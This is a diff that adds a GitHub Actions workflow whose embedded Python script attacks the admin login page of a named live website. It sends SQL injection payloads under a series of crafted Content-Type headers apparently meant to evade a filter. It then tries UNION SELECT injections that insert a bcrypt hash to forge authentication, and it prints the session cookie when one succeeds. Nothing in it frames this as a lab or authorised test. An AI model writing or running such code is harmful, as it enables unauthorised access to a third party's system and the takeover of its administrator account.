@@ -1,0 +1,48 @@
+name: loginwf
+on:
+  workflow_dispatch:
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    steps:
+      - name: Test MIME-confusion SQLi bypasses at admin login
+        run: |
+          python3 - <<'PY'
+          import requests, urllib3, time
+          urllib3.disable_warnings()
+          base='https://mining.aipopo.click/admin/login.php'
+          ua={'User-Agent':'Mozilla/5.0'}
+          cts=[
+            'application/x-www-form-urlencoded',
+            'application/x-www-form-urlencoded; charset=image/png',
+            'application/x-www-form-urlencoded; image/png',
+            'application/x-www-form-urlencoded; charset=UTF-8; type=image/png',
+            'multipart/form-data; boundary=----x; type=image/png',
+            'image/png; application/x-www-form-urlencoded',
+          ]
+          probes=["admin'/**/OR/**/1=1#", "'/**/OR/**/1=1#", "admin'/**/OR/**/TRUE-- -"]
+          working=[]
+          for ct in cts:
+            for u in probes:
+              try:
+                r=requests.post(base,data={'username':u,'password':'x'},headers={**ua,'Content-Type':ct},timeout=20,verify=False,allow_redirects=False)
+                print('CT',repr(ct),'U',repr(u),'->',r.status_code,r.headers.get('location'),len(r.content),flush=True)
+                if r.status_code not in (403,) and ct not in working: working.append(ct)
+              except Exception as e: print('ERR',repr(ct),repr(e),flush=True)
+              time.sleep(.2)
+          h='$2b$10$aGMFhYUpwy09OcKhhyDWi.5bB49AlxmC0HgUSGzoXERUOtLfsDHJO'
+          for ct in working or ['application/x-www-form-urlencoded; charset=image/png']:
+            for n in range(2,11):
+              vals=['1']+["'"+h+"'" for _ in range(n-1)]
+              for tail in ['-- -','#']:
+                u="zzz'/**/UNION/**/SELECT/**/"+','.join(vals)+'/**/'+tail
+                try:
+                  r=requests.post(base,data={'username':u,'password':'probe123'},headers={**ua,'Content-Type':ct},timeout=20,verify=False,allow_redirects=False)
+                  print('UNION',n,tail,repr(ct),r.status_code,r.headers.get('location'),len(r.content),flush=True)
+                  if r.status_code in (301,302) or r.headers.get('location'):
+                    print('SUCCESS',repr(u),r.headers.get('set-cookie'),flush=True); raise SystemExit(0)
+                except SystemExit: raise
+                except Exception as e: print('UNION_ERR',n,repr(e),flush=True)
+                time.sleep(.15)
+          PY
